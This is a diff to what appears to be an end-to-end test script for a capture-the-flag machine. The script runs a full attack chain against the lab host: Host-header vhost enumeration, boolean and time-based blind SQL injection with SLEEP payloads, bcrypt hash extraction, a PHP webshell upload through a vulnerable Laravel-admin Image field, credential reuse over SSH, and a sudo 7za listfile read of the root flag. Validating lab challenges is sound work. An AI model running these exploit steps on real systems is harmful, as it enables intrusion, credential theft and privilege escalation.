@@ -5,24 +5,31 @@ import bcrypt
 import os
 import re
 import subprocess
+import socket
 import tempfile
 import time
 import uuid
 
 import requests
 
+TARGET_IP = os.environ.get("TARGET_IP")
+if not TARGET_IP:
+    raise RuntimeError("TARGET_IP must be supplied by the isolated E2E runner")
 MAIN = "http://usage.trytopwn.test"
-ADMIN = "http://admin.usage.trytopwn.test"
+EXPECTED_ADMIN_HOST = "admin.usage.trytopwn.test"
+ADMIN = None
 EXPECTED_DB = os.environ["EXPECTED_DB_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
+STAGE = os.environ.get("USAGE_STAGE", "integrated")
+if STAGE not in {"blind", "avatar", "integrated", "listfile"}:
+    raise SystemExit("USAGE_STAGE must be blind, avatar, integrated or listfile")
 session = requests.Session()
 session.trust_env = False
 # Player network must not reach database, X Protocol, PHP-FPM or Monit.
-import socket
 for blocked_port in (3306, 33060, 9000, 2812):
     try:
-        socket.create_connection(("usage.trytopwn.test", blocked_port), timeout=1).close()
+        socket.create_connection((TARGET_IP, blocked_port), timeout=1).close()
     except OSError:
         pass
     else:
@@ -57,6 +64,56 @@ def run(cmd, timeout=25, allowed_codes=(0,)):
             "\nstderr=" + result.stderr[-1200:]
         )
     return result.stdout + result.stderr
+
+# Start from the literal target IP. The default vhost must redirect to the
+# documented public hostname; no admin hostname is preconfigured in DNS.
+ip_entry = session.get("http://" + TARGET_IP + "/", allow_redirects=False, timeout=15)
+assert ip_entry.status_code == 301 and ip_entry.headers.get("Location") == MAIN + "/"
+try:
+    socket.gethostbyname("usage.trytopwn.test")
+except OSError:
+    pass
+else:
+    raise AssertionError("public hostname was pre-mapped before the player discovered the IP redirect")
+with open("/etc/hosts", "a", encoding="utf-8") as hosts:
+    hosts.write("\n" + TARGET_IP + "\tusage.trytopwn.test\n")
+assert socket.gethostbyname("usage.trytopwn.test") == TARGET_IP
+print("PASS: literal target IP:80 redirect, followed by the required public hosts mapping", flush=True)
+
+# Discover the separate admin vhost by probing Host values against the same
+# target IP. Only after a real login page is found is the hostname mapped.
+def discover_admin_vhost():
+    unknown = session.get(
+        "http://" + TARGET_IP + "/auth/login",
+        headers={"Host": "unknown.usage.trytopwn.test"},
+        allow_redirects=False,
+        timeout=15,
+    )
+    assert unknown.status_code == 301 and unknown.headers.get("Location", "").startswith(MAIN)
+    discovered = None
+    for prefix in ("portal", "admin", "manage", "dev", "staging", "internal"):
+        candidate = prefix + ".usage.trytopwn.test"
+        response = session.get(
+            "http://" + TARGET_IP + "/auth/login",
+            headers={"Host": candidate},
+            allow_redirects=False,
+            timeout=15,
+        )
+        if response.status_code == 200 and 'name="username"' in response.text:
+            discovered = candidate
+            break
+    assert discovered == EXPECTED_ADMIN_HOST, ("admin vhost discovery failed", discovered)
+    try:
+        socket.gethostbyname(discovered)
+    except OSError:
+        pass
+    else:
+        raise AssertionError("hidden admin vhost was pre-resolved before discovery")
+    with open("/etc/hosts", "a", encoding="utf-8") as hosts:
+        hosts.write("\n" + TARGET_IP + "\t" + discovered + "\n")
+    assert socket.gethostbyname(discovered) == TARGET_IP
+    print("PASS: Host enumeration discovers the admin vhost before adding its hosts mapping", flush=True)
+    return "http://" + discovered
 
 # Discover the ordinary application and create a real account through its form.
 home = session.get(MAIN + "/", timeout=15)
@@ -122,8 +179,6 @@ db_flag = extract_ascii(
 assert db_flag == EXPECTED_DB, ("database Flag mismatch", db_flag)
 assert re.fullmatch(r"TTP\{[a-z2-7]{16}\}", db_flag)
 print("PASS: extracted the exact version-baked Flag from the real admin_users.remember_token field", flush=True)
-
-
 # Time-based blind SQLi is a separate assertion, not inferred from the boolean
 # response test. The true predicate must cause a real MySQL SLEEP() delay.
 start = time.monotonic()
@@ -134,6 +189,9 @@ post_forgot(email + "' AND IF(1=2,SLEEP(1),0)-- -", csrf)
 false_delay = time.monotonic() - start
 assert true_delay - false_delay >= 0.8, (true_delay, false_delay)
 print("PASS: genuine MySQL time-based blind condition produces a measurable SLEEP delay", flush=True)
+if STAGE == "blind":
+    print("PASS: Blind Recovery completed from a fresh target instance", flush=True)
+    raise SystemExit(0)
 
 hash_chars = []
 for position in range(1, 61):
@@ -168,6 +226,7 @@ print("PASS: cracked the recovered bcrypt hash offline", flush=True)
 
 # Authenticate to the real vulnerable Laravel-admin 1.8.19 package and use
 # its native AuthController profile setting form / Image field.
+ADMIN = discover_admin_vhost()
 admin_session = requests.Session()
 admin_session.trust_env = False
 login_page = admin_session.get(ADMIN + "/auth/login", timeout=15)
@@ -211,6 +270,18 @@ assert webshell.status_code == 200 and b"uid=1000(dash)" in webshell.content, (
     webshell.status_code, webshell.content[-800:]
 )
 print("PASS: real Laravel-admin vulnerable Image field upload -> PHP executes as dash", flush=True)
+user_probe = session.get(
+    MAIN + "/uploads/images/avatar.gif.php",
+    params={"cmd": "cat /home/dash/user.txt"},
+    timeout=20,
+)
+assert user_probe.status_code == 200 and EXPECTED_USER.encode() in user_probe.content, (
+    "uploaded PHP foothold did not retrieve the exact User Flag", user_probe.content[-800:]
+)
+print("PASS: uploaded PHP foothold retrieved the exact User Flag as dash", flush=True)
+if STAGE == "avatar":
+    print("PASS: Admin Avatar Upload completed from a fresh target instance", flush=True)
+    raise SystemExit(0)
 
 key_response = session.get(
     MAIN + "/uploads/images/avatar.gif.php",
@@ -239,7 +310,12 @@ dash_output = run(ssh_base + ["dash@usage.trytopwn.test", "id; cat /home/dash/us
 assert EXPECTED_USER in dash_output and "uid=1000(dash)" in dash_output
 monit_match = re.search(r"allow admin:([a-f0-9]{16})", dash_output)
 assert monit_match, "Monit credential not found in dash's real .monitrc"
-print("PASS: SSH with recovered dash key and read User Flag / Monit config", flush=True)
+dash_root_denial = run(ssh_base + [
+    "dash@usage.trytopwn.test",
+    "test ! -r /root/root.txt && echo ROOT_FLAG_DENIED",
+])
+assert "ROOT_FLAG_DENIED" in dash_root_denial, "dash must not read the Root Flag before privilege escalation"
+print("PASS: dash can read its User Flag but cannot read the protected Root Flag", flush=True)
 
 monit_password = monit_match.group(1)
 xander_output = run([
@@ -248,10 +324,14 @@ xander_output = run([
     "-o", "UserKnownHostsFile=/dev/null",
     "-o", "LogLevel=ERROR",
     "-o", "ConnectTimeout=10",
-    "xander@usage.trytopwn.test", "id; sudo -n -l",
+    "xander@usage.trytopwn.test",
+    "id; sudo -n -l; test ! -r /home/dash/user.txt && echo USER_FLAG_DENIED; test ! -r /root/root.txt && echo ROOT_FLAG_DENIED",
 ])
 assert "uid=1001(xander)" in xander_output and "/usr/bin/7za" in xander_output
-print("PASS: Monit credential reuse authenticates the real xander system account", flush=True)
+assert "USER_FLAG_DENIED" in xander_output and "ROOT_FLAG_DENIED" in xander_output, (
+    "xander must not directly read dash's User Flag or the Root Flag", xander_output
+)
+print("PASS: Monit credential reuse authenticates xander; Unix permissions deny direct User/Root Flag reads", flush=True)
 
 # Exercise p7zip's real @listfile parsing under the real sudo rule. The
 # symlinked listfile is /root/root.txt; its contents are disclosed in 7za's
@@ -279,3 +359,4 @@ try:
 except OSError:
     pass
 print("PASS: complete independent player -> boolean/time SQLi -> admin upload -> dash -> xander -> root Flag chain", flush=True)
+print("PASS: " + STAGE + " Challenge completed from a fresh target instance", flush=True)
